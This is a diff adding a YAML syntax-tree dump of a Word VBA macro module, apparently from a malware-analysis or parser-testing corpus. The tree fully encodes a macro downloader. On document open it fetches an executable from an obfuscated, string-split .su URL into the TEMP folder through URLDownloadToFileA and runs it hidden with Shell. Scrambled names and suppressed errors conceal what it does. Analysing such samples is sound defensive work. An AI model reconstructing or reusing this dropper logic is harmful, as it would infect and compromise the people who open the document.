@@ -1,0 +1,989 @@
+case: d6b8ce8397d06d649bca003ded54e751fb35fa1b531c95cc603a8d8f22ffe845
+modules:
+- path: scripts/d6b8ce8397d06d649bca003ded54e751fb35fa1b531c95cc603a8d8f22ffe845/NewMacros.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"NewMacros"'
+    - type: statement
+      line: 2
+      kind:
+        type: declare
+        visibility: private
+        ptr_safe: false
+        kind: function
+        name: Hdfr45iuoyr
+        lib: urlmon
+        alias: URLDownloadToFileA
+        parameters:
+        - name: imbuIdb4x
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        - name: F3KQJvZvL
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        - name: GeBiKVj35
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        - name: LeMCQnPgP
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        - name: SOIrsyJYk
+          dimensions: null
+          mode: by_val
+          optional: false
+          param_array: false
+          typ: Long
+          default: null
+        return_type: Long
+    - type: procedure
+      procedure:
+        line: 10
+        end_line: 12
+        name: SiGa4rtiongi
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 11
+          kind:
+            type: call
+            callee:
+              source: C0rlinge34
+              kind:
+                type: identifier
+                name: C0rlinge34
+            args: []
+            explicit_call: false
+    - type: procedure
+      procedure:
+        line: 13
+        end_line: 15
+        name: Auto_Open
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 14
+          kind:
+            type: call
+            callee:
+              source: SiGa4rtiongi
+              kind:
+                type: identifier
+                name: SiGa4rtiongi
+            args: []
+            explicit_call: false
+    - type: procedure
+      procedure:
+        line: 16
+        end_line: 18
+        name: AutoOpen
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 17
+          kind:
+            type: call
+            callee:
+              source: Auto_Open
+              kind:
+                type: identifier
+                name: Auto_Open
+            args: []
+            explicit_call: false
+    - type: procedure
+      procedure:
+        line: 20
+        end_line: 27
+        name: G4wringro
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters:
+        - name: asd
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        return_type: null
+        body:
+        - line: 21
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: p0tngou3yor
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 23
+          kind:
+            type: assignment
+            target:
+              source: p0tngou3yor
+              kind:
+                type: identifier
+                name: p0tngou3yor
+            value:
+              source: Environ("TEMP")
+              kind:
+                type: call
+                callee:
+                  source: Environ
+                  kind:
+                    type: identifier
+                    name: Environ
+                args:
+                - name: null
+                  value:
+                    source: '"TEMP"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: TEMP
+            set: false
+            explicit_let: false
+        - line: 24
+          kind:
+            type: call
+            callee:
+              source: Hdfr45iuoyr
+              kind:
+                type: identifier
+                name: Hdfr45iuoyr
+            args:
+            - source: '0'
+              kind:
+                type: literal
+                literal: number
+                value: '0'
+            - source: asd
+              kind:
+                type: identifier
+                name: asd
+            - source: p0tngou3yor & "\" & "rsrs.exe"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: p0tngou3yor & "\"
+                  kind:
+                    type: binary
+                    operator: '&'
+                    left:
+                      source: p0tngou3yor
+                      kind:
+                        type: identifier
+                        name: p0tngou3yor
+                    right:
+                      source: '"\"'
+                      kind:
+                        type: literal
+                        literal: string
+                        value: \
+                right:
+                  source: '"rsrs.exe"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: rsrs.exe
+            - source: '0'
+              kind:
+                type: literal
+                literal: number
+                value: '0'
+            - source: '0'
+              kind:
+                type: literal
+                literal: number
+                value: '0'
+            explicit_call: false
+        - line: 26
+          kind:
+            type: call
+            callee:
+              source: Shell
+              kind:
+                type: identifier
+                name: Shell
+            args:
+            - source: p0tngou3yor & "\" & "rsrs.exe"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: p0tngou3yor & "\"
+                  kind:
+                    type: binary
+                    operator: '&'
+                    left:
+                      source: p0tngou3yor
+                      kind:
+                        type: identifier
+                        name: p0tngou3yor
+                    right:
+                      source: '"\"'
+                      kind:
+                        type: literal
+                        literal: string
+                        value: \
+                right:
+                  source: '"rsrs.exe"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: rsrs.exe
+            - source: vbHide
+              kind:
+                type: identifier
+                name: vbHide
+            explicit_call: false
+    - type: procedure
+      procedure:
+        line: 29
+        end_line: 31
+        name: asdsadadasdasdsadasdasdsadasdasdasdsadasdasdasdasdasdsadasdsasdassad
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body: []
+    - type: procedure
+      procedure:
+        line: 32
+        end_line: 46
+        name: C0rlinge34
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 33
+          kind:
+            type: on_error
+            mode:
+              type: resume_next
+        - line: 34
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: sendie45uis
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 35
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: a
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 36
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: aa
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 37
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: jadsadasjdajsdjasdjas
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 38
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: asdjasdjas9ddnasudiasbdiasud
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 38
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: asadjasdasdasdasd
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 39
+          kind:
+            type: assignment
+            target:
+              source: sendie45uis
+              kind:
+                type: identifier
+                name: sendie45uis
+            value:
+              source: Environ("TEMP")
+              kind:
+                type: call
+                callee:
+                  source: Environ
+                  kind:
+                    type: identifier
+                    name: Environ
+                args:
+                - name: null
+                  value:
+                    source: '"TEMP"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: TEMP
+            set: false
+            explicit_let: false
+        - line: 40
+          kind:
+            type: file_system
+            operation:
+              type: kill
+              path:
+                source: sendie45uis & "\rsrs.exe"
+                kind:
+                  type: binary
+                  operator: '&'
+                  left:
+                    source: sendie45uis
+                    kind:
+                      type: identifier
+                      name: sendie45uis
+                  right:
+                    source: '"\rsrs.exe"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: \rsrs.exe
+        - line: 41
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: Sgwamyu64
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 42
+          kind:
+            type: assignment
+            target:
+              source: Sgwamyu64
+              kind:
+                type: identifier
+                name: Sgwamyu64
+            value:
+              source: '"http:" & "//" & "keshm" & "oney" & ".su/" & "ad" & "obe" & ".php"'
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: '"http:" & "//" & "keshm" & "oney" & ".su/" & "ad" & "obe"'
+                  kind:
+                    type: binary
+                    operator: '&'
+                    left:
+                      source: '"http:" & "//" & "keshm" & "oney" & ".su/" & "ad"'
+                      kind:
+                        type: binary
+                        operator: '&'
+                        left:
+                          source: '"http:" & "//" & "keshm" & "oney" & ".su/"'
+                          kind:
+                            type: binary
+                            operator: '&'
+                            left:
+                              source: '"http:" & "//" & "keshm" & "oney"'
+                              kind:
+                                type: binary
+                                operator: '&'
+                                left:
+                                  source: '"http:" & "//" & "keshm"'
+                                  kind:
+                                    type: binary
+                                    operator: '&'
+                                    left:
+                                      source: '"http:" & "//"'
+                                      kind:
+                                        type: binary
+                                        operator: '&'
+                                        left:
+                                          source: '"http:"'
+                                          kind:
+                                            type: literal
+                                            literal: string
+                                            value: 'http:'
+                                        right:
+                                          source: '"//"'
+                                          kind:
+                                            type: literal
+                                            literal: string
+                                            value: //
+                                    right:
+                                      source: '"keshm"'
+                                      kind:
+                                        type: literal
+                                        literal: string
+                                        value: keshm
+                                right:
+                                  source: '"oney"'
+                                  kind:
+                                    type: literal
+                                    literal: string
+                                    value: oney
+                            right:
+                              source: '".su/"'
+                              kind:
+                                type: literal
+                                literal: string
+                                value: .su/
+                        right:
+                          source: '"ad"'
+                          kind:
+                            type: literal
+                            literal: string
+                            value: ad
+                    right:
+                      source: '"obe"'
+                      kind:
+                        type: literal
+                        literal: string
+                        value: obe
+                right:
+                  source: '".php"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: .php
+            set: false
+            explicit_let: false
+        - line: 44
+          kind:
+            type: call
+            callee:
+              source: G4wringro
+              kind:
+                type: identifier
+                name: G4wringro
+            args:
+            - source: Replace(Sgwamyu64, " ", "")
+              kind:
+                type: call
+                callee:
+                  source: Replace
+                  kind:
+                    type: identifier
+                    name: Replace
+                args:
+                - name: null
+                  value:
+                    source: Sgwamyu64
+                    kind:
+                      type: identifier
+                      name: Sgwamyu64
+                - name: null
+                  value:
+                    source: '" "'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: ' '
+                - name: null
+                  value:
+                    source: '""'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: ''
+            explicit_call: true
+    - type: procedure
+      procedure:
+        line: 48
+        end_line: 50
+        name: GLsapqirr
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 49
+          kind:
+            type: call
+            callee:
+              source: SiGa4rtiongi
+              kind:
+                type: identifier
+                name: SiGa4rtiongi
+            args: []
+            explicit_call: false
+    - type: procedure
+      procedure:
+        line: 51
+        end_line: 53
+        name: FTBgUhEPj
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 52
+          kind:
+            type: call
+            callee:
+              source: SiGa4rtiongi
+              kind:
+                type: identifier
+                name: SiGa4rtiongi
+            args: []
+            explicit_call: false
+    diagnostics: []
+  expressions:
+  - line: 11
+    context: call.callee
+    expression:
+      source: C0rlinge34
+      kind:
+        type: identifier
+        name: C0rlinge34
+  - line: 14
+    context: call.callee
+    expression:
+      source: SiGa4rtiongi
+      kind:
+        type: identifier
+        name: SiGa4rtiongi
+  - line: 17
+    context: call.callee
+    expression:
+      source: Auto_Open
+      kind:
+        type: identifier
+        name: Auto_Open
+  - line: 23
+    context: assignment.target
+    expression:
+      source: p0tngou3yor
+      kind:
+        type: identifier
+        name: p0tngou3yor
+  - line: 23
+    context: assignment.value
+    expression:
+      source: Environ("TEMP")
+      kind:
+        type: call
+        callee:
+          source: Environ
+          kind:
+            type: identifier
+            name: Environ
+        args:
+        - name: null
+          value:
+            source: '"TEMP"'
+            kind:
+              type: literal
+              literal: string
+              value: TEMP
+  - line: 24
+    context: call.callee
+    expression:
+      source: Hdfr45iuoyr
+      kind:
+        type: identifier
+        name: Hdfr45iuoyr
+  - line: 24
+    context: call.arg
+    expression:
+      source: '0'
+      kind:
+        type: literal
+        literal: number
+        value: '0'
+  - line: 24
+    context: call.arg
+    expression:
+      source: asd
+      kind:
+        type: identifier
+        name: asd
+  - line: 24
+    context: call.arg
+    expression:
+      source: p0tngou3yor & "\" & "rsrs.exe"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: p0tngou3yor & "\"
+          kind:
+            type: binary
+            operator: '&'
+            left:
+              source: p0tngou3yor
+              kind:
+                type: identifier
+                name: p0tngou3yor
+            right:
+              source: '"\"'
+              kind:
+                type: literal
+                literal: string
+                value: \
+        right:
+          source: '"rsrs.exe"'
+          kind:
+            type: literal
+            literal: string
+            value: rsrs.exe
+  - line: 24
+    context: call.arg
+    expression:
+      source: '0'
+      kind:
+        type: literal
+        literal: number
+        value: '0'
+  - line: 24
+    context: call.arg
+    expression:
+      source: '0'
+      kind:
+        type: literal
+        literal: number
+        value: '0'
+  - line: 26
+    context: call.callee
+    expression:
+      source: Shell
+      kind:
+        type: identifier
+        name: Shell
+  - line: 26
+    context: call.arg
+    expression:
+      source: p0tngou3yor & "\" & "rsrs.exe"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: p0tngou3yor & "\"
+          kind:
+            type: binary
+            operator: '&'
+            left:
+              source: p0tngou3yor
+              kind:
+                type: identifier
+                name: p0tngou3yor
+            right:
+              source: '"\"'
+              kind:
+                type: literal
+                literal: string
+                value: \
+        right:
+          source: '"rsrs.exe"'
+          kind:
+            type: literal
+            literal: string
+            value: rsrs.exe
+  - line: 26
+    context: call.arg
+    expression:
+      source: vbHide
+      kind:
+        type: identifier
+        name: vbHide
+  - line: 39
+    context: assignment.target
+    expression:
+      source: sendie45uis
+      kind:
+        type: identifier
+        name: sendie45uis
+  - line: 39
+    context: assignment.value
+    expression:
+      source: Environ("TEMP")
+      kind:
+        type: call
+        callee:
+          source: Environ
+          kind:
+            type: identifier
+            name: Environ
+        args:
+        - name: null
+          value:
+            source: '"TEMP"'
+            kind:
+              type: literal
+              literal: string
+              value: TEMP
+  - line: 40
+    context: filesystem.path
+    expression:
+      source: sendie45uis & "\rsrs.exe"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sendie45uis
+          kind:
+            type: identifier
+            name: sendie45uis
+        right:
+          source: '"\rsrs.exe"'
+          kind:
+            type: literal
+            literal: string
+            value: \rsrs.exe
+  - line: 42
+    context: assignment.target
+    expression:
+      source: Sgwamyu64
+      kind:
+        type: identifier
+        name: Sgwamyu64
+  - line: 42
+    context: assignment.value
+    expression:
+      source: '"http:" & "//" & "keshm" & "oney" & ".su/" & "ad" & "obe" & ".php"'
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: '"http:" & "//" & "keshm" & "oney" & ".su/" & "ad" & "obe"'
+          kind:
+            type: binary
+            operator: '&'
+            left:
+              source: '"http:" & "//" & "keshm" & "oney" & ".su/" & "ad"'
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: '"http:" & "//" & "keshm" & "oney" & ".su/"'
+                  kind:
+                    type: binary
+                    operator: '&'
+                    left:
+                      source: '"http:" & "//" & "keshm" & "oney"'
+                      kind:
+                        type: binary
+                        operator: '&'
+                        left:
+                          source: '"http:" & "//" & "keshm"'
+                          kind:
+                            type: binary
+                            operator: '&'
+                            left:
+                              source: '"http:" & "//"'
+                              kind:
+                                type: binary
+                                operator: '&'
+                                left:
+                                  source: '"http:"'
+                                  kind:
+                                    type: literal
+                                    literal: string
+                                    value: 'http:'
+                                right:
+                                  source: '"//"'
+                                  kind:
+                                    type: literal
+                                    literal: string
+                                    value: //
+                            right:
+                              source: '"keshm"'
+                              kind:
+                                type: literal
+                                literal: string
+                                value: keshm
+                        right:
+                          source: '"oney"'
+                          kind:
+                            type: literal
+                            literal: string
+                            value: oney
+                    right:
+                      source: '".su/"'
+                      kind:
+                        type: literal
+                        literal: string
+                        value: .su/
+                right:
+                  source: '"ad"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: ad
+            right:
+              source: '"obe"'
+              kind:
+                type: literal
+                literal: string
+                value: obe
+        right:
+          source: '".php"'
+          kind:
+            type: literal
+            literal: string
+            value: .php
+  - line: 44
+    context: call.callee
+    expression:
+      source: G4wringro
+      kind:
+        type: identifier
+        name: G4wringro
+  - line: 44
+    context: call.arg
+    expression:
+      source: Replace(Sgwamyu64, " ", "")
+      kind:
+        type: call
+        callee:
+          source: Replace
+          kind:
+            type: identifier
+            name: Replace
+        args:
+        - name: null
+          value:
+            source: Sgwamyu64
+            kind:
+              type: identifier
+              name: Sgwamyu64
+        - name: null
+          value:
+            source: '" "'
+            kind:
+              type: literal
+              literal: string
+              value: ' '
+        - name: null
+          value:
+            source: '""'
+            kind:
+              type: literal
+              literal: string
+              value: ''
+  - line: 49
+    context: call.callee
+    expression:
+      source: SiGa4rtiongi
+      kind:
+        type: identifier
+        name: SiGa4rtiongi
+  - line: 52
+    context: call.callee
+    expression:
+      source: SiGa4rtiongi
+      kind:
+        type: identifier
+        name: SiGa4rtiongi
+- path: scripts/d6b8ce8397d06d649bca003ded54e751fb35fa1b531c95cc603a8d8f22ffe845/ThisDocument.cls
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"ThisDocument"'
+    - type: attribute
+      line: 2
+      name: VB_Base
+      value: '"1Normal.ThisDocument"'
+    - type: attribute
+      line: 3
+      name: VB_GlobalNameSpace
+      value: 'False'
+    - type: attribute
+      line: 4
+      name: VB_Creatable
+      value: 'False'
+    - type: attribute
+      line: 5
+      name: VB_PredeclaredId
+      value: 'True'
+    - type: attribute
+      line: 6
+      name: VB_Exposed
+      value: 'True'
+    - type: attribute
+      line: 7
+      name: VB_TemplateDerived
+      value: 'True'
+    - type: attribute
+      line: 8
+      name: VB_Customizable
+      value: 'True'
+    diagnostics: []
+  expressions: []
